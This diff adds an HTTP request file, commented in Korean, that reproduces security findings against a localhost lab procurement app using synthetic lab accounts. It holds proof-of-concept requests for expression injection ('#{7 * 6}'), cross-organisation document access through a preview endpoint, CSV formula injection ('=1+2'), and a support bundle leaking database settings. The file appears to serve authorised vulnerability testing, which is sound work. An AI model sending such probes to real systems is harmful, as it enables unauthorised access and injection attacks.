@@ -1,0 +1,66 @@
+# 취약점 재현용 요청 (localhost, 합성 데이터, 본인이 만든 레코드만 사용)
+# 위에서부터 한 블록씩 ▶ 를 누르세요. 각 요청은 한 번만 보냅니다.
+# PFV-2026-002(SQL)는 과제 규칙에 따라 실제로 보내지 않고 정적 호출 경로와 mock 테스트로만 증명합니다.
+
+@base = http://127.0.0.1:18080
+
+### 0. 상태 확인
+GET {{base}}/api/health
+
+### 1. 로그인: 분석 담당 (ANALYST)
+POST {{base}}/api/auth/login
+Content-Type: application/json
+
+{"email":"analyst@hanul.example","password":"Analyst-lab-2026!"}
+
+> {% client.global.set("analyst", response.body.accessToken); %}
+
+### 2. 로그인: 열람자 (READER)
+POST {{base}}/api/auth/login
+Content-Type: application/json
+
+{"email":"reader@hanul.example","password":"Reader-lab-2026!"}
+
+> {% client.global.set("reader", response.body.accessToken); %}
+
+### 3. 로그인: 매니저 (MANAGER)
+POST {{base}}/api/auth/login
+Content-Type: application/json
+
+{"email":"manager@hanul.example","password":"Manager-lab-2026!"}
+
+> {% client.global.set("manager", response.body.accessToken); %}
+
+### PFV-2026-001 (1/2) 로그인 없이 견적 접수, totalCaption에 계산식만 넣음
+POST {{base}}/api/portal/rfqs/hanul-office-2026/quotes
+Content-Type: application/json
+
+{"supplierName":"재현 공급사","contactEmail":"poc@example.test","total":1000,"preferences":{"totalCaption":"#{7 * 6}"}}
+
+> {% client.global.set("receipt", response.body.receipt); %}
+
+### PFV-2026-001 (2/2) 3초쯤 기다린 뒤 영수증 조회 → caption 확인
+GET {{base}}/api/portal/receipts/{{receipt}}
+
+### PFV-2026-003 (1/2) 열람자가 다른 조직 문서 상세 조회 (기대: 404)
+GET {{base}}/api/documents/9
+Authorization: Bearer {{reader}}
+
+### PFV-2026-003 (2/2) 같은 문서의 미리보기 → 내용이 보이는지 확인
+GET {{base}}/api/documents/9/preview
+Authorization: Bearer {{reader}}
+
+### PFV-2026-004 (1/2) 분석 담당이 수식 이름의 거래처 등록
+POST {{base}}/api/suppliers
+Content-Type: application/json
+Authorization: Bearer {{analyst}}
+
+{"name":"=1+2","contactEmail":"poc@example.test","category":"OFFICE"}
+
+### PFV-2026-004 (2/2) 거래처 CSV 내보내기 → "=1+2" 줄 확인
+GET {{base}}/api/suppliers/export.csv
+Authorization: Bearer {{reader}}
+
+### PFV-2026-005 매니저 지원 번들 → databaseUrl, workingDirectory 확인
+GET {{base}}/api/support/bundle
+Authorization: Bearer {{manager}}
